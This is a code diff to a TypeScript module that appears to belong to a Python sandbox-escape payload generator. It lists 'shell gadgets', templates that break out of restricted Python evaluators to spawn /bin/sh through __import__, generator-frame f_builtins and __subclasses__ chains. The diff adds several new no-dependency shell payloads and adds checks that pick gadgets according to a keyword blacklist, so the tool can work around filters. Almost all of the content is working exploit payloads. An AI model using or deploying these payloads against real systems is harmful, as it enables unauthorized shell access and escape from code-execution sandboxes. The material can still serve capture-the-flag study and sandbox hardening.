@@ -85,6 +85,10 @@ export const shellGadgets: Gadget[] = [
     description: 'breakpoint() — drops into pdb, then !/bin/sh',
     produces: 'shell',
     requires: {},
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     template: 'breakpoint()',
     priority: 4,
   },
@@ -105,6 +109,10 @@ export const shellGadgets: Gadget[] = [
     description: "builtins['__import__']('os').system('/bin/sh') — no os dep needed",
     produces: 'shell',
     requires: { builtins: 'builtins' },
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     template: "{builtins}['__import__']('os').system('/bin/sh')",
     priority: 4,
   },
@@ -113,6 +121,10 @@ export const shellGadgets: Gadget[] = [
     description: "builtins['__import__']('subprocess').call('/bin/sh', shell=True)",
     produces: 'shell',
     requires: { builtins: 'builtins' },
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     template: "{builtins}['__import__']('subprocess').call('/bin/sh', shell=True)",
     priority: 4,
   },
@@ -121,6 +133,10 @@ export const shellGadgets: Gadget[] = [
     description: "builtins['__import__']('os').popen('/bin/sh') — one-liner popen shell",
     produces: 'shell',
     requires: { builtins: 'builtins' },
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     template: "{builtins}['__import__']('os').popen('/bin/sh')",
     priority: 4,
   },
@@ -129,6 +145,10 @@ export const shellGadgets: Gadget[] = [
     description: "builtins['__import__']('os').execl('/bin/sh', 'sh') — one-liner execl shell",
     produces: 'shell',
     requires: { builtins: 'builtins' },
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     template: "{builtins}['__import__']('os').execl('/bin/sh', 'sh')",
     priority: 5,
   },
@@ -137,6 +157,10 @@ export const shellGadgets: Gadget[] = [
     description: "builtins['__import__']('os').execvp('sh', ['sh']) — one-liner execvp shell",
     produces: 'shell',
     requires: { builtins: 'builtins' },
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     template: "{builtins}['__import__']('os').execvp('sh', ['sh'])",
     priority: 5,
   },
@@ -145,6 +169,10 @@ export const shellGadgets: Gadget[] = [
     description: "builtins['__import__']('subprocess').run('/bin/sh', shell=True) — one-liner subprocess.run shell",
     produces: 'shell',
     requires: { builtins: 'builtins' },
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     template: "{builtins}['__import__']('subprocess').run('/bin/sh', shell=True)",
     priority: 4,
   },
@@ -153,6 +181,10 @@ export const shellGadgets: Gadget[] = [
     description: "builtins['__import__']('pty').spawn('/bin/sh') — one-liner pty shell",
     produces: 'shell',
     requires: { builtins: 'builtins' },
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
     template: "{builtins}['__import__']('pty').spawn('/bin/sh')",
     priority: 5,
   },
@@ -189,5 +221,71 @@ export const shellGadgets: Gadget[] = [
     requires: { base: 'class_obj' },
     template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['__import__']('pty').spawn('/bin/sh')",
     priority: 8,
+  },
+
+  // === Self-contained no-builtins shell gadgets (no deps required) ===
+  {
+    id: 'shell_gen_frame_import_os_system',
+    description: '(a for a in ()).gi_frame.f_builtins[\'__import__\'](\'os\').system(\'/bin/sh\') — gen frame builtins, import os, system shell',
+    produces: 'shell',
+    requires: {},
+    template: "(a for a in ()).gi_frame.f_builtins['__import__']('os').system('/bin/sh')",
+    priority: 6,
+  },
+  {
+    id: 'shell_gen_frame_import_subprocess_call',
+    description: '(a for a in ()).gi_frame.f_builtins[\'__import__\'](\'subprocess\').call(\'/bin/sh\', shell=True) — gen frame, import subprocess, call shell',
+    produces: 'shell',
+    requires: {},
+    template: "(a for a in ()).gi_frame.f_builtins['__import__']('subprocess').call('/bin/sh', shell=True)",
+    priority: 6,
+  },
+  {
+    id: 'shell_self_list_subclass_os_system',
+    description: '[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'__import__\'](\'os\').system(\'/bin/sh\') — list subclass chain to os.system shell',
+    produces: 'shell',
+    requires: {},
+    template: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').system('/bin/sh')",
+    priority: 8,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'shell_self_dict_subclass_os_system',
+    description: '{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'__import__\'](\'os\').system(\'/bin/sh\') — dict subclass chain to os.system shell',
+    produces: 'shell',
+    requires: {},
+    template: "{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').system('/bin/sh')",
+    priority: 9,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'shell_self_str_subclass_os_system',
+    description: '\'\'.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'__import__\'](\'os\').system(\'/bin/sh\') — string subclass chain to os.system shell',
+    produces: 'shell',
+    requires: {},
+    template: "''.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').system('/bin/sh')",
+    priority: 8,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'shell_self_list_subclass_import_subprocess_popen',
+    description: '[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'__import__\'](\'subprocess\').Popen(\'/bin/sh\', shell=True).wait() — list subclass to subprocess.Popen shell',
+    produces: 'shell',
+    requires: {},
+    template: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('subprocess').Popen('/bin/sh', shell=True).wait()",
+    priority: 9,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
 ];
